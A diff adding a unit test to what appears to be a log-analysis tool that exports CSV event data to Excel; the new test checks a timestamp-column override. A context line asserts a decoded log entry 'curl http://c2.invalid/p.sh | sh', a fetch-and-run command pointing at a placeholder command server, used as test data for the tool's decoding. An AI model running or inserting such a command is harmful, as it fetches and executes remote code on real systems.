@@ -243,6 +243,31 @@ class TestExcelExport(unittest.TestCase):
             dec_col = hdr_names.index("decoded_line")
             self.assertIn("curl http://c2.invalid/p.sh | sh", rows3[1][dec_col][2])
 
+    def test_explicit_ts_col_override(self) -> None:
+        env = os.environ.copy()
+        env["PYTHONPATH"] = _SRC_DIR
+        with tempfile.TemporaryDirectory(prefix="mh_xl_tscol_") as tmp:
+            csv_path = os.path.join(tmp, "multi_ts.csv")
+            xlsx_path = os.path.join(tmp, "multi_ts.xlsx")
+            with open(csv_path, "w", encoding="utf-8", newline="") as fh:
+                w = csv.writer(fh)
+                w.writerow(["IngestedTime", "EventCreated", "DeviceName", "Message"])
+                w.writerow(["2026-12-27 12:00:00", "2026-12-20 08:15:00", "srv01", "first"])
+                w.writerow(["2026-12-27 12:05:00", "2026-12-21 09:30:00", "srv01", "second"])
+
+            with self.assertRaises(ValueError):
+                xl.csv_to_excel(csv_path, xlsx_path, ts_column="NoSuchCol")
+
+            p = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "excel", csv_path, "-o", xlsx_path, "--ts-col", "EventCreated"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p.returncode, 0, p.stderr)
+            parts = _read_xlsx_parts(xlsx_path)
+            legend_rows = _sheet_rows_with_styles(parts["xl/worksheets/sheet2.xml"])
+            self.assertEqual(legend_rows[1][4][2], "2026-12-20 08:15:00")
+            self.assertEqual(legend_rows[1][5][2], "2026-12-21 09:30:00")
+
 
 if __name__ == "__main__":
     unittest.main()
